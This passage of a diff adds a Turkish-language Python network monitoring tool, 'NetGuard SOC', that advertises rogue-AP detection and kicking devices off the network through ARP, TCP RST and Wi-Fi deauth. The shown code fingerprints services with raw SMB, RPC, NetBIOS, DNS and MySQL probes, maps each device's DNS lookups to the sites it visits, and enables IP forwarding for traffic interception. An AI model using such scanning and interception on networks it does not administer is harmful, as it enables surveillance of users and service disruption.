@@ -1,0 +1,5317 @@
+#!/usr/bin/env python3
+"""
+net_monitor.py - NetGuard SOC v5.0
+Sahte Wi-Fi (Rogue AP), Akıllı Site Ayrıştırma, Gelişmiş IP/Port/Banner Analizi,
+Hız Sınırlama (QoS), Hibrit Ağdan Atma (ARP + TCP RST + 802.11 Deauth) Merkezi
+"""
+import argparse
+import csv
+import io
+import ipaddress
+import json
+import os
+import random
+import re
+import shutil
+import socket
+import ssl
+import struct
+import subprocess
+import sys
+import threading
+import time
+import urllib.parse
+import urllib.request
+from collections import Counter, deque
+from concurrent.futures import ThreadPoolExecutor
+from datetime import datetime
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+
+import psutil
+
+try:
+    from mac_vendor_lookup import MacLookup
+    _MAC = MacLookup()
+except Exception:
+    _MAC = None
+
+try:
+    from scapy.all import (
+        ARP, DNS, DNSQR, DNSRR, Dot11, Dot11Deauth, Ether, IP, RadioTap, TCP, UDP,
+        AsyncSniffer, conf, getmacbyip, send, sendp
+    )
+    conf.verb = 0
+    HAS_SCAPY = True
+except Exception:
+    HAS_SCAPY = False
+
+IS_WIN = os.name == "nt"
+NOWIN = 0x08000000 if IS_WIN else 0
+
+G, Y, RED, C, GR, B, R = ("\033[92m", "\033[93m", "\033[91m", "\033[96m",
+                          "\033[90m", "\033[1m", "\033[0m")
+BARS = "▁▂▃▄▅▆▇█"
+PORTS = [21, 22, 23, 25, 53, 80, 110, 135, 139, 143, 443, 445, 554, 631, 1433, 3306, 3389, 5000, 5900, 8008, 8009, 8080, 8443, 9100, 62078]
+
+PORT_NAMES = {
+    21: "FTP", 22: "SSH", 23: "Telnet", 25: "SMTP", 53: "DNS",
+    80: "HTTP Web", 110: "POP3", 135: "RPC", 139: "NetBIOS", 143: "IMAP",
+    443: "HTTPS Web", 445: "SMB Paylaşım", 554: "RTSP Kamera", 631: "IPP Yazıcı",
+    1433: "MSSQL", 3306: "MySQL", 3389: "Uzak Masaüstü (RDP)", 5000: "UPnP / Web",
+    5900: "VNC Ekran", 8008: "Chromecast", 8009: "Cast Servisi", 8080: "HTTP Proxy/Panel",
+    8443: "HTTPS Alt", 9100: "Ağ Yazıcısı", 62078: "Apple iPhone Sync"
+}
+
+LOG_DIR = "logs"
+ALIAS_FILE = os.path.join(LOG_DIR, "aliases.json")
+DEVICE_TYPE_FILE = os.path.join(LOG_DIR, "device_types.json")
+VULN_FILE = os.path.join(LOG_DIR, "vulnerabilities.json")
+HIST_LEN = 300
+DEV_HIST_LEN = 90
+CTX = {}
+EVENTS = deque(maxlen=400)
+DNS_LOGS = deque(maxlen=800)
+
+NOISE_DOMAINS = (
+    "gvt1.com", "gvt2.com", "gvt3.com", "1e100.net", "googleapis.com",
+    "gstatic.com", "googleusercontent.com", "msedge.net", "akadns.net",
+    "akamaiedge.net", "akamaihd.net", "cloudfront.net", "amazonaws.com",
+    "azureedge.net", "trafficmanager.net", "windowsupdate.com", "microsoft.com",
+    "office.com", "office365.com", "live.com", "bing.com", "msn.com",
+    "digicert.com", "ocsp", "crl.", "ntp.org", "pool.ntp.org",
+    "crashlytics.com", "app-measurement.com", "doubleclick.net",
+    "googlesyndication.com", "googleadservices.com", "sentry.io",
+    "prodregistryv2.org", "npcap.com", "clients4.google.com", "clients6.google.com"
+)
+
+SITE_NORMALIZER = [
+    (("facebook.com", "fbcdn.net", "fbsbx.com", "messenger.com"), "facebook.com", "Facebook"),
+    (("instagram.com", "cdninstagram.com"), "instagram.com", "Instagram"),
+    (("whatsapp.net", "whatsapp.com"), "whatsapp.com", "WhatsApp"),
+    (("youtube.com", "googlevideo.com", "ytimg.com", "youtu.be"), "youtube.com", "YouTube"),
+    (("tiktok.com", "tiktokcdn.com", "tiktokv.com", "byteoversea.com"), "tiktok.com", "TikTok"),
+    (("twitter.com", "x.com", "twimg.com", "t.co"), "x.com", "X (Twitter)"),
+    (("netflix.com", "nflxvideo.net", "nflxso.net", "nflxext.com"), "netflix.com", "Netflix"),
+    (("spotify.com", "scdn.co", "spotifycdn.com"), "spotify.com", "Spotify"),
+    (("discord.com", "discordapp.com", "discord.gg", "discordapp.net"), "discord.com", "Discord"),
+    (("twitch.tv", "ttvnw.net", "jtvnw.net"), "twitch.tv", "Twitch"),
+    (("icloud.com", "apple.com", "mzstatic.com", "cdn-apple.com"), "apple.com", "Apple / iCloud"),
+    (("steampowered.com", "steamcontent.com", "steamcommunity.com"), "steampowered.com", "Steam"),
+    (("epicgames.com", "unrealengine.com"), "epicgames.com", "Epic Games"),
+    (("openai.com", "chatgpt.com", "oaistatic.com"), "chatgpt.com", "ChatGPT / OpenAI"),
+    (("claude.ai", "anthropic.com"), "claude.ai", "Claude AI"),
+    (("github.com", "githubusercontent.com"), "github.com", "GitHub"),
+    (("trendyol.com", "tycdn.net"), "trendyol.com", "Trendyol"),
+    (("hepsiburada.com", "hepsiburada.net"), "hepsiburada.com", "Hepsiburada"),
+    (("sahibinden.com", "shbdn.com"), "sahibinden.com", "Sahibinden"),
+    (("amazon.com", "amazon.com.tr", "media-amazon.com"), "amazon.com.tr", "Amazon"),
+    (("google.com", "google.com.tr"), "google.com", "Google"),
+]
+
+VENDOR_HINTS = [
+    ("apple", "Apple (iPhone/Mac)"),
+    ("samsung", "Samsung (Telefon/TV)"),
+    ("xiaomi", "Xiaomi (Telefon/IoT)"),
+    ("huawei", "Huawei (Telefon/Modem)"),
+    ("oppo", "Android Telefon"), ("vivo", "Android Telefon"),
+    ("oneplus", "Android Telefon"),
+    ("tp-link", "TP-Link (Router/IoT)"),
+    ("ruijie", "Ruijie Ağ Cihazı"),
+    ("zyxel", "Ağ Cihazı"), ("zte", "Ağ Cihazı"), ("ubiquiti", "Ağ Cihazı"),
+    ("mikrotik", "Ağ Cihazı"), ("netgear", "Ağ Cihazı"),
+    ("d-link", "Ağ Cihazı"), ("arcadyan", "Ağ Cihazı"),
+    ("sagemcom", "Ağ Cihazı"), ("technicolor", "Ağ Cihazı"),
+    ("espressif", "IoT Cihaz (ESP)"), ("tuya", "Akıllı Ev (Tuya)"),
+    ("raspberry", "Raspberry Pi"),
+    ("intel", "Bilgisayar (Intel)"), ("realtek", "Bilgisayar/Ethernet"),
+    ("liteon", "Bilgisayar/Wi-Fi Kartı"), ("azurewave", "Bilgisayar/Wi-Fi Kartı"),
+    ("cloud network", "Bilgisayar/Ağ Kartı"), ("wnc", "Ağ Modülü"),
+    ("microsoft", "Microsoft (PC/Xbox)"),
+    ("sony", "Sony (TV/PlayStation)"), ("nintendo", "Oyun Konsolu"),
+    ("lg elec", "LG (TV/Telefon)"),
+    ("hewlett", "HP (Yazıcı/PC)"), ("canon", "Yazıcı"),
+    ("epson", "Yazıcı"), ("brother", "Yazıcı"),
+    ("google", "Google (Chromecast/Nest)"),
+    ("amazon", "Amazon (Echo/Fire TV)"),
+    ("hikvision", "IP Kamera"), ("dahua", "IP Kamera"),
+]
+
+
+def parse_clean_site(raw_domain: str):
+    d = raw_domain.rstrip(".").lower()
+    if d.startswith("www."):
+        d = d[4:]
+
+    for suffixes, root_site, brand in SITE_NORMALIZER:
+        for suf in suffixes:
+            if d == suf or d.endswith("." + suf):
+                return root_site, brand, False
+
+    for noise in NOISE_DOMAINS:
+        if d == noise or d.endswith("." + noise) or noise in d:
+            parts = d.split(".")
+            root = ".".join(parts[-2:]) if len(parts) >= 2 else d
+            return root, "Sistem / Arka Plan", True
+
+    parts = d.split(".")
+    if len(parts) >= 3 and parts[-1] in ("tr", "uk", "de", "fr", "jp") and parts[-2] in ("com", "net", "org", "edu", "gov"):
+        root = ".".join(parts[-3:])
+    elif len(parts) >= 2:
+        root = ".".join(parts[-2:])
+    else:
+        root = d
+
+    brand = root.split(".")[0].capitalize()
+    return root, brand, False
+
+
+# ---------------------------------------------------------------- kalıcı cihaz isimleri (Aliases)
+def load_aliases():
+    try:
+        if os.path.exists(ALIAS_FILE):
+            with open(ALIAS_FILE, "r", encoding="utf-8") as f:
+                return json.load(f)
+    except Exception:
+        pass
+    return {}
+
+
+def save_alias(mac: str, alias: str):
+    aliases = load_aliases()
+    mac = mac.upper().replace(":", "-")
+    if alias.strip():
+        aliases[mac] = alias.strip()
+    else:
+        aliases.pop(mac, None)
+    try:
+        os.makedirs(LOG_DIR, exist_ok=True)
+        with open(ALIAS_FILE, "w", encoding="utf-8") as f:
+            json.dump(aliases, f, indent=2, ensure_ascii=False)
+    except Exception:
+        pass
+    return aliases
+
+
+def load_device_types():
+    try:
+        if os.path.exists(DEVICE_TYPE_FILE):
+            with open(DEVICE_TYPE_FILE, "r", encoding="utf-8") as f:
+                return json.load(f)
+    except Exception:
+        pass
+    return {}
+
+
+def save_device_type(mac: str, dtype: str):
+    types = load_device_types()
+    mac = mac.upper().replace(":", "-")
+    if dtype.strip():
+        types[mac] = dtype.strip()
+    else:
+        types.pop(mac, None)
+    try:
+        os.makedirs(LOG_DIR, exist_ok=True)
+        with open(DEVICE_TYPE_FILE, "w", encoding="utf-8") as f:
+            json.dump(types, f, indent=2, ensure_ascii=False)
+    except Exception:
+        pass
+    return types
+
+
+def load_vulns():
+    try:
+        if os.path.exists(VULN_FILE):
+            with open(VULN_FILE, "r", encoding="utf-8") as f:
+                data = json.load(f)
+                return data if isinstance(data, list) else []
+    except Exception:
+        pass
+    return []
+
+
+def _save_vulns(items):
+    try:
+        os.makedirs(LOG_DIR, exist_ok=True)
+        with open(VULN_FILE, "w", encoding="utf-8") as f:
+            json.dump(items, f, indent=2, ensure_ascii=False)
+    except Exception:
+        pass
+
+
+def add_vuln_record(ip, mac, port, service, version, cve_id, severity, note):
+    items = load_vulns()
+    rec = {
+        "id": f"v_{int(time.time() * 1000)}_{random.randint(100, 999)}",
+        "ip": (ip or "").strip(),
+        "mac": (mac or "").upper().replace(":", "-"),
+        "port": str(port or ""),
+        "service": (service or "").strip(),
+        "version": (version or "").strip(),
+        "cve": (cve_id or "NOT").strip().upper(),
+        "severity": (severity or "Orta").strip(),
+        "note": (note or "").strip(),
+        "status": "Açık",
+        "created_at": datetime.now().strftime("%Y-%m-%d %H:%M"),
+        "updated_at": datetime.now().strftime("%Y-%m-%d %H:%M"),
+    }
+    items.insert(0, rec)
+    _save_vulns(items)
+    add_event("uyarı", f"Zafiyet/Yama kaydı eklendi: {rec['ip']} [{rec['cve']} - {rec['severity']}]")
+    return rec
+
+
+def update_vuln_status(vid, status):
+    items = load_vulns()
+    for it in items:
+        if it.get("id") == vid:
+            it["status"] = status
+            it["updated_at"] = datetime.now().strftime("%Y-%m-%d %H:%M")
+            _save_vulns(items)
+            add_event("bilgi", f"Zafiyet durumu güncellendi: {it.get('ip')} [{it.get('cve')}] -> {status}")
+            return True, "Durum güncellendi"
+    return False, "Kayıt bulunamadı"
+
+
+def delete_vuln_record(vid):
+    items = load_vulns()
+    new_items = [it for it in items if it.get("id") != vid]
+    if len(new_items) == len(items):
+        return False, "Kayıt bulunamadı"
+    _save_vulns(new_items)
+    return True, "Kayıt silindi"
+
+
+_CVE_CACHE = {}
+
+
+def search_nvd_cves(query, limit=8):
+    """NIST NVD 2.0 API üzerinden anahtar kelime/sürüm için CVE araması yapar."""
+    q = (query or "").strip()
+    if not q:
+        return False, "Arama terimi boş olamaz", 0, []
+
+    cache_key = (q.lower(), limit)
+    cached = _CVE_CACHE.get(cache_key)
+    if cached and (time.monotonic() - cached[0] < 600):
+        return True, "Önbellekten getirildi", cached[1], cached[2]
+
+    url = (
+        "https://services.nvd.nist.gov/rest/json/cves/2.0?keywordSearch="
+        + urllib.parse.quote(q)
+        + f"&resultsPerPage={limit}"
+    )
+    req = urllib.request.Request(
+        url,
+        headers={
+            "User-Agent": "NetGuard-SOC/5.0",
+            "Accept": "application/json",
+        },
+    )
+    try:
+        with urllib.request.urlopen(req, timeout=12) as resp:
+            data = json.loads(resp.read().decode("utf-8", errors="ignore"))
+    except Exception as e:
+        return False, f"NVD API bağlantı hatası: {e}", 0, []
+
+    total = int(data.get("totalResults", 0))
+    sev_map = {
+        "CRITICAL": "Kritik",
+        "HIGH": "Yüksek",
+        "MEDIUM": "Orta",
+        "LOW": "Düşük",
+    }
+    items = []
+    for entry in data.get("vulnerabilities", []):
+        cve = entry.get("cve", {})
+        cid = cve.get("id", "")
+        if not cid:
+            continue
+        pub = (cve.get("published") or "")[:10]
+        descs = cve.get("descriptions") or []
+        desc = next((d.get("value", "") for d in descs if d.get("lang") == "en"), "")
+        if not desc and descs:
+            desc = descs[0].get("value", "")
+        if len(desc) > 240:
+            desc = desc[:237].rstrip() + "..."
+
+        score = None
+        sev_raw = ""
+        metrics = cve.get("metrics") or {}
+        for key in ("cvssMetricV31", "cvssMetricV30", "cvssMetricV2"):
+            arr = metrics.get(key)
+            if arr and isinstance(arr, list):
+                m0 = arr[0]
+                cdata = m0.get("cvssData") or {}
+                score = cdata.get("baseScore")
+                sev_raw = (cdata.get("baseSeverity") or m0.get("baseSeverity") or "").upper()
+                break
+
+        items.append({
+            "id": cid,
+            "published": pub,
+            "score": score,
+            "severity": sev_map.get(sev_raw, "Orta"),
+            "description": desc,
+            "url": f"https://nvd.nist.gov/vuln/detail/{cid}",
+        })
+
+    _CVE_CACHE[cache_key] = (time.monotonic(), total, items)
+    return True, f"{total} sonuç bulundu", total, items
+
+
+# ---------------------------------------------------------------- olay & log yardımcıları
+def add_event(kind, msg):
+    now = datetime.now().strftime("%H:%M:%S")
+    EVENTS.appendleft({"time": now, "kind": kind, "msg": msg})
+    try:
+        os.makedirs(LOG_DIR, exist_ok=True)
+        path = os.path.join(LOG_DIR, "events.log")
+        with open(path, "a", encoding="utf-8") as f:
+            f.write(f"[{datetime.now():%Y-%m-%d %H:%M:%S}] [{kind.upper()}] {msg}\n")
+    except OSError:
+        pass
+
+
+def log_traffic_csv(traffic, gw, net):
+    path = os.path.join(LOG_DIR, "traffic_log.csv")
+    new = not os.path.exists(path)
+    try:
+        os.makedirs(LOG_DIR, exist_ok=True)
+        with open(path, "a", newline="", encoding="utf-8") as f:
+            w = csv.writer(f)
+            if new:
+                w.writerow(["timestamp", "download_mbps", "upload_mbps",
+                            "gateway_ping_ms", "internet_ping_ms"])
+            w.writerow([datetime.now().isoformat(timespec="seconds"),
+                        round(traffic.cur_d, 4), round(traffic.cur_u, 4),
+                        gw.h[-1] if gw.h else "",
+                        net.h[-1] if net.h else ""])
+    except OSError:
+        pass
+
+
+# ---------------------------------------------------------------- ağ & sistem yardımcıları
+def run(cmd, timeout=5):
+    try:
+        return subprocess.run(cmd, capture_output=True, text=True,
+                              errors="replace", timeout=timeout,
+                              creationflags=NOWIN).stdout
+    except Exception:
+        return ""
+
+
+def set_ip_forwarding(enable: bool):
+    if IS_WIN:
+        val = "Enabled" if enable else "Disabled"
+        reg_val = "1" if enable else "0"
+        svc_cmd = (
+            "Set-Service RemoteAccess -StartupType Manual -ErrorAction SilentlyContinue; "
+            "Start-Service RemoteAccess -ErrorAction SilentlyContinue;"
+        ) if enable else ""
+        cmd = (
+            f"{svc_cmd} "
+            f"Set-NetIPInterface -Forwarding {val} -ErrorAction SilentlyContinue; "
+            f"Set-ItemProperty -Path 'HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Tcpip\\Parameters' "
+            f"-Name 'IPEnableRouter' -Value {reg_val} -ErrorAction SilentlyContinue"
+        )
+        run(["powershell", "-NoProfile", "-Command", cmd], timeout=6)
+    else:
+        val = "1" if enable else "0"
+        run(["sysctl", "-w", f"net.ipv4.ip_forward={val}"], timeout=3)
+
+
+def set_fw_block(target_ip: str, enable: bool):
+    if not IS_WIN:
+        return
+    rule_name = f"NetGuard_Block_{target_ip}"
+    if enable:
+        cmd = (f"Remove-NetFirewallRule -DisplayName '{rule_name}' -ErrorAction SilentlyContinue; "
+               f"New-NetFirewallRule -DisplayName '{rule_name}' -Direction Inbound -RemoteAddress {target_ip} -Action Block | Out-Null; "
+               f"New-NetFirewallRule -DisplayName '{rule_name}' -Direction Outbound -RemoteAddress {target_ip} -Action Block | Out-Null")
+        run(["powershell", "-NoProfile", "-Command", cmd], timeout=4)
+    else:
+        cmd = f"Remove-NetFirewallRule -DisplayName '{rule_name}' -ErrorAction SilentlyContinue"
+        run(["powershell", "-NoProfile", "-Command", cmd], timeout=4)
+
+
+def send_wol(mac: str):
+    clean = re.sub(r"[^0-9A-Fa-f]", "", mac)
+    if len(clean) != 12:
+        return False, "Geçersiz MAC adresi"
+    data = bytes.fromhex("FF" * 6 + clean * 16)
+    with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as s:
+        s.setsockopt(socket.SOL_SOCKET, socket.SO_BROADCAST, 1)
+        s.sendto(data, ("255.255.255.255", 9))
+    add_event("bilgi", f"Wake-on-LAN paketi gönderildi: {mac}")
+    return True, "Uyandırma (WoL) paketi gönderildi"
+
+
+def ping_once(ip, timeout_ms=800):
+    if IS_WIN:
+        cmd = ["ping", "-n", "1", "-w", str(timeout_ms), ip]
+    else:
+        cmd = ["ping", "-c", "1", "-W", str(max(1, timeout_ms // 1000)), ip]
+    out = run(cmd, timeout_ms / 1000 + 2)
+    if not re.search(r"ttl=", out, re.I):
+        return None
+    m = re.search(r"[=<]\s*([\d.]+)\s*ms", out, re.I)
+    return float(m.group(1)) if m else 1.0
+
+
+def find_gateway():
+    if IS_WIN:
+        out = run(["route", "print", "-4", "0.0.0.0"])
+        best = None
+        pat = (r"^\s*0\.0\.0\.0\s+0\.0\.0\.0\s+(\d+\.\d+\.\d+\.\d+)\s+"
+               r"(\d+\.\d+\.\d+\.\d+)\s+(\d+)")
+        for m in re.finditer(pat, out, re.M):
+            gw, ip, metric = m.group(1), m.group(2), int(m.group(3))
+            if best is None or metric < best[2]:
+                best = (gw, ip, metric)
+        return (best[0], best[1]) if best else (None, None)
+    out = run(["ip", "route", "show", "default"])
+    m = re.search(r"default via (\S+) dev (\S+)", out)
+    if m:
+        gw, dev = m.groups()
+        for a in psutil.net_if_addrs().get(dev, []):
+            if a.family == socket.AF_INET:
+                return gw, a.address
+        return gw, None
+    return None, None
+
+
+def iface_info(ip=None, name=None):
+    for n, addrs in psutil.net_if_addrs().items():
+        if name and n != name:
+            continue
+        v4 = next((a for a in addrs if a.family == socket.AF_INET), None)
+        if not v4 or (ip and v4.address != ip):
+            continue
+        mac = next((a.address.replace(":", "-").upper() for a in addrs
+                    if a.family == psutil.AF_LINK), "")
+        return n, v4.address, v4.netmask, mac
+    return None
+
+
+def read_arp(net):
+    out = run(["arp", "-a"] if IS_WIN else ["arp", "-an"])
+    res = {}
+    pat = (r"(\d+\.\d+\.\d+\.\d+)\)?\s+(?:at\s+)?"
+           r"([0-9a-fA-F]{2}(?:[-:][0-9a-fA-F]{2}){5})")
+    for ip, mac in re.findall(pat, out):
+        mac = mac.replace(":", "-").upper()
+        try:
+            addr = ipaddress.ip_address(ip)
+        except ValueError:
+            continue
+        if (addr not in net or addr == net.broadcast_address
+                or addr == net.network_address):
+            continue
+        if mac in ("FF-FF-FF-FF-FF-FF", "00-00-00-00-00-00"):
+            continue
+        res[ip] = mac
+    return res
+
+
+def vendor_of(mac):
+    if not _MAC:
+        return "Bilinmiyor"
+    try:
+        return _MAC.lookup(mac.replace("-", ":"))
+    except Exception:
+        return "Bilinmiyor"
+
+
+def hostname_of(ip):
+    try:
+        h = socket.gethostbyaddr(ip)[0].split(".")[0]
+        if h and h != ip:
+            return h
+    except Exception:
+        pass
+    if IS_WIN:
+        out = run(["nbtstat", "-A", ip], timeout=1.5)
+        m = re.search(r"^\s*([A-Za-z0-9_-]+)\s+<00>\s+UNIQUE", out, re.M)
+        if m:
+            return m.group(1)
+    return ""
+
+
+def get_http_title(ip, ports):
+    for p in (80, 8080):
+        if p in ports:
+            try:
+                url = f"http://{ip}:{p}"
+                req = urllib.request.Request(url, headers={"User-Agent": "Mozilla/5.0"})
+                with urllib.request.urlopen(req, timeout=1.0) as resp:
+                    html = resp.read(4096).decode("utf-8", errors="ignore")
+                    m = re.search(r"<title[^>]*>(.*?)</title>", html, re.I | re.S)
+                    if m:
+                        title = re.sub(r"\s+", " ", m.group(1)).strip()
+                        if title and len(title) < 60:
+                            return title
+            except Exception:
+                pass
+    return ""
+
+
+def _parse_version_from_text(port, text):
+    """Ham servis yanıtından (banner/header) yazılım adı ve sürümünü ayrıştırır."""
+    if not text:
+        return ""
+    # HTTP / RTSP Server veya X-Powered-By başlığı
+    m_srv = re.search(r"^Server:\s*([^\r\n]+)", text, re.M | re.I)
+    m_pwr = re.search(r"^X-Powered-By:\s*([^\r\n]+)", text, re.M | re.I)
+    if m_srv:
+        ver = m_srv.group(1).strip()
+        if m_pwr:
+            ver += f" ({m_pwr.group(1).strip()})"
+        return ver[:80]
+    if m_pwr:
+        return m_pwr.group(1).strip()[:80]
+
+    first = text.splitlines()[0].strip() if text.splitlines() else ""
+
+    # SSH: SSH-2.0-OpenSSH_8.9p1 Ubuntu-...
+    if port == 22 or first.startswith("SSH-"):
+        m = re.match(r"SSH-[\d.]+-([^\s]+)(?:\s+(.+))?", first)
+        if m:
+            sw = m.group(1).replace("_", " ")
+            extra = f" ({m.group(2).strip()[:30]})" if m.group(2) else ""
+            return (sw + extra)[:80]
+
+    # VNC: RFB 003.008
+    if port == 5900 or first.startswith("RFB "):
+        m = re.match(r"RFB\s+0*(\d+)\.0*(\d+)", first)
+        if m:
+            return f"VNC (RFB {m.group(1)}.{m.group(2)})"
+
+    # FTP / SMTP / POP3 / IMAP
+    if port in (21, 25, 110, 143):
+        cleaned = re.sub(r"^(?:220[\s-]+|\+OK\s+|\*\s+OK\s+)", "", first, flags=re.I).strip()
+        return cleaned[:80]
+
+    # HTTP durum satırı
+    if first.startswith("HTTP/"):
+        return first[:60]
+
+    return first[:80]
+
+
+def _probe_smb(ip, port=445):
+    """SMB2/SMB3 Negotiate Protocol isteği göndererek gerçek SMB sürümünü ve imzalama durumunu okur."""
+    try:
+        # 0x0311 (SMB 3.1.1) ek NegotiateContext gerektirdiği için Windows'ta hata döndürebilir;
+        # standart SMB2/3 diyalektleriyle güvenli el sıkışma yapılır.
+        dialects = (0x0202, 0x0210, 0x0300, 0x0302)
+        hdr = (
+            b"\xfeSMB"
+            + struct.pack("<HHIHHIIQIIQ", 64, 0, 0, 0, 1, 0, 0, 0, 0, 0, 0)
+            + b"\x00" * 16
+        )
+        body = (
+            struct.pack("<HHHHI", 36, len(dialects), 1, 0, 0)
+            + b"\x00" * 16
+            + b"\x00" * 8
+            + b"".join(struct.pack("<H", d) for d in dialects)
+        )
+        payload = hdr + body
+        pkt = b"\x00" + len(payload).to_bytes(3, "big") + payload
+
+        with socket.create_connection((ip, port), timeout=1.0) as s:
+            s.settimeout(1.0)
+            s.sendall(pkt)
+            resp = s.recv(512)
+            if len(resp) >= 74 and resp[4:8] == b"\xfeSMB":
+                nt_status = struct.unpack("<I", resp[12:16])[0]
+                if nt_status == 0:
+                    sec_mode, dialect = struct.unpack("<HH", resp[70:74])
+                    d_map = {
+                        0x0202: "SMB 2.0.2",
+                        0x0210: "SMB 2.1",
+                        0x0300: "SMB 3.0",
+                        0x0302: "SMB 3.0.2",
+                        0x0311: "SMB 3.1.1",
+                        0x02FF: "SMB 2.x",
+                    }
+                    if dialect in d_map:
+                        ver = d_map[dialect]
+                        sign_txt = "İmzalama Zorunlu" if (sec_mode & 0x02) else ("İmzalama Aktif" if (sec_mode & 0x01) else "İmzalama Kapalı")
+                        return f"{ver} ({sign_txt})", f"Dialect 0x{dialect:04x} · SecurityMode 0x{sec_mode:02x}"
+                return "SMB2/SMB3 Servisi", f"SMB2 yanıtı alındı (NTSTATUS 0x{nt_status:08x})"
+            if len(resp) >= 8 and resp[4:8] == b"\xffSMB":
+                return "SMBv1 (Eski Protokol)", "Legacy SMBv1 yanıtı alındı"
+    except Exception:
+        pass
+    return "", ""
+
+
+def _probe_msrpc(ip, port=135):
+    """DCE/RPC v5.0 Endpoint Mapper (EPMAP) Bind isteği ile Microsoft RPC sürümünü doğrular."""
+    try:
+        # DCE/RPC v5.0 Bind (frag_len=72, EPMAP UUID e1af8308-5d1f-11c9-91a4-08002b14a0fa v3.0)
+        bind_pkt = bytes.fromhex(
+            "05000b03100000004800000001000000"
+            "b810b810000000000100000000000100"
+            "0883afe11f5dc91191a408002b14a0fa"
+            "03000000045d888aeb1cc9119fe80800"
+            "2b10486002000000"
+        )
+        with socket.create_connection((ip, port), timeout=1.0) as s:
+            s.settimeout(1.0)
+            s.sendall(bind_pkt)
+            resp = s.recv(256)
+            if len(resp) >= 16 and resp[0] == 5:
+                major, minor, ptype = resp[0], resp[1], resp[2]
+                if ptype == 12:  # Bind Ack
+                    sec_addr = ""
+                    if len(resp) >= 26:
+                        slen = struct.unpack("<H", resp[24:26])[0]
+                        if 0 < slen <= 64 and len(resp) >= 26 + slen:
+                            sec_addr = resp[26:26 + slen].rstrip(b"\x00").decode("ascii", errors="ignore")
+                    banner = f"DCE/RPC Bind Ack · Endpoint: {sec_addr}" if sec_addr else "DCE/RPC Bind Ack"
+                    return f"Microsoft DCE/RPC v{major}.{minor} (EPMAP)", banner
+                if ptype == 13:  # Bind Nak
+                    return f"Microsoft DCE/RPC v{major}.{minor}", "DCE/RPC Bind Nak"
+    except Exception:
+        pass
+    return "", ""
+
+
+def _probe_netbios(ip):
+    """UDP 137 (NBNS Node Status) sorgusu ile NetBIOS makine adı ve çalışma grubunu çözer."""
+    try:
+        # Standart NBSTAT '*' sorgusu
+        query = (
+            b"\x82\x28\x00\x00\x00\x01\x00\x00\x00\x00\x00\x00"
+            b"\x20CKAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\x00"
+            b"\x00\x21\x00\x01"
+        )
+        with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as s:
+            s.settimeout(0.9)
+            s.sendto(query, (ip, 137))
+            resp, _ = s.recvfrom(1024)
+            if len(resp) > 57:
+                num_names = resp[56]
+                host_name = ""
+                group_name = ""
+                idx = 57
+                for _ in range(min(num_names, 16)):
+                    if idx + 18 > len(resp):
+                        break
+                    raw_n = resp[idx:idx + 15].decode("ascii", errors="ignore").strip()
+                    suffix = resp[idx + 15]
+                    flags = struct.unpack(">H", resp[idx + 16:idx + 18])[0]
+                    is_group = bool(flags & 0x8000)
+                    if raw_n and not raw_n.startswith("\x01"):
+                        if is_group and not group_name and suffix == 0x00:
+                            group_name = raw_n
+                        elif not is_group and not host_name and suffix in (0x00, 0x20):
+                            host_name = raw_n
+                    idx += 18
+                if host_name or group_name:
+                    full = f"{group_name}\\{host_name}" if (group_name and host_name) else (host_name or group_name)
+                    return f"NetBIOS-SSN ({full})", f"NBNS Adı: {full}"
+    except Exception:
+        pass
+    return "NetBIOS Session Service (SMB/NBSS)", "TCP/139 oturum servisi açık"
+
+
+def _probe_dns(ip):
+    """UDP 53 üzerinden CHAOS version.bind sorgusu ile DNS sunucu sürümünü okur."""
+    try:
+        # version.bind TXT CH
+        pkt = bytes.fromhex(
+            "123401000001000000000000"
+            "0776657273696f6e0462696e6400"
+            "00100003"
+        )
+        with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as s:
+            s.settimeout(0.8)
+            s.sendto(pkt, (ip, 53))
+            resp, _ = s.recvfrom(512)
+            if len(resp) >= 12 and resp[:2] == b"\x12\x34":
+                ancount = struct.unpack(">H", resp[6:8])[0]
+                if ancount > 0:
+                    # TXT yanıt metnini paket sonundan yakala
+                    txt_m = re.findall(rb"[A-Za-z0-9._/\- ]{4,50}", resp[28:])
+                    for cand in reversed(txt_m):
+                        s_cand = cand.decode("ascii", errors="ignore").strip()
+                        if s_cand and s_cand.lower() not in ("version", "bind"):
+                            return f"DNS ({s_cand})", f"version.bind: {s_cand}"
+                return "DNS Sunucu (UDP/TCP 53)", "DNS sorgusuna yanıt verdi"
+    except Exception:
+        pass
+    return "DNS Servisi", ""
+
+
+def probe_service_banner(ip, port):
+    """Port açıksa protokole özel yoklama yapar; (version, raw_banner) döndürür."""
+    # Windows / SMB / RPC / NetBIOS ikili protokolleri
+    if port == 445:
+        return _probe_smb(ip, port)
+    if port == 135:
+        return _probe_msrpc(ip, port)
+    if port == 139:
+        return _probe_netbios(ip)
+    if port == 53:
+        return _probe_dns(ip)
+    if port == 62078:
+        return "Apple lockdownd (iOS Wi-Fi Sync)", "Apple Mobil Cihaz Senkronizasyon Servisi"
+
+    # HTTPS / TLS portları
+    if port in (443, 8443):
+        try:
+            ctx = ssl.create_default_context()
+            ctx.check_hostname = False
+            ctx.verify_mode = ssl.CERT_NONE
+            with socket.create_connection((ip, port), timeout=0.9) as raw_sock:
+                with ctx.wrap_socket(raw_sock, server_hostname=ip) as ss:
+                    ss.settimeout(0.9)
+                    tls_ver = ss.version() or "TLS"
+                    req = f"HEAD / HTTP/1.1\r\nHost: {ip}\r\nUser-Agent: NetGuard-SOC/5.0\r\nConnection: close\r\n\r\n"
+                    ss.sendall(req.encode("ascii", errors="ignore"))
+                    data = ss.recv(1024).decode("utf-8", errors="ignore").strip()
+                    ver = _parse_version_from_text(port, data)
+                    first_line = data.splitlines()[0].strip() if data else ""
+                    if ver and not ver.startswith("HTTP/"):
+                        return f"{ver} [{tls_ver}]", first_line[:80]
+                    return f"HTTPS ({tls_ver})", first_line[:80]
+        except Exception:
+            return "HTTPS / TLS", ""
+
+    # MySQL (3306) ikili el sıkışma paketi
+    if port == 3306:
+        try:
+            with socket.create_connection((ip, port), timeout=0.8) as s:
+                s.settimeout(0.8)
+                raw = s.recv(256)
+                if len(raw) > 6 and raw[4] == 0x0A:
+                    end = raw.find(b"\x00", 5)
+                    if end != -1:
+                        ver_str = raw[5:end].decode("utf-8", errors="ignore").strip()
+                        return f"MySQL / MariaDB {ver_str}", f"Protocol v10 · {ver_str}"
